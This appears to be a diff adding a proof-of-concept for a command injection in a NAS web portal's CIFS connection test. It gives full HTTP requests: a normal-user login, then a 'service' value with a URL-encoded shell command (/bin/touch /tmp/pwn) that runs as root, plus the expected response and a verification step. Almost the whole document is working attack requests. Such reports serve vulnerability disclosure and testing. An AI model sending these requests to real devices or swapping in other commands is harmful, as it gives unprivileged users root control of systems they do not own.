@@ -1,0 +1,26 @@
+[Step 1] Log in as any non-administrator account. The response contains "isadministrators": false and a session id.
+POST /portal/apis/login.cgi HTTP/1.1
+Host: <target>:8000
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 51
+Connection: close
+
+act=login&account=user1&password=Passw0rd%21&stay=1
+
+[Step 2] Inject a command through the CIFS service string. The handler reports a failed mount, but the injected command runs as root before the mount is attempted.
+POST /portal/apis/accessControl/cifsdrive.cgi?sid=<sid from Step 1> HTTP/1.1
+Host: <target>:8000
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 93
+Connection: close
+
+act=test_connect&guest=1&service=%2F%2F127.0.0.1%2Fs%22%3B%2Fbin%2Ftouch%20%2Ftmp%2Fpwn%3B%22
+
+Expected response (the mount failure is expected and irrelevant):
+HTTP/1.1 200 OK
+Content-type: text/plain; charset=utf-8
+
+{ "success": false, "error_code": 5018, "error_msg": "Unable to mount the specified service. (-61)" }
+
+[Verification] The command /bin/touch /tmp/pwn was executed as root: /tmp/pwn exists on the NAS.
+A benign request with service=%2F%2F127.0.0.1%2Fs (//127.0.0.1/s) creates no file.
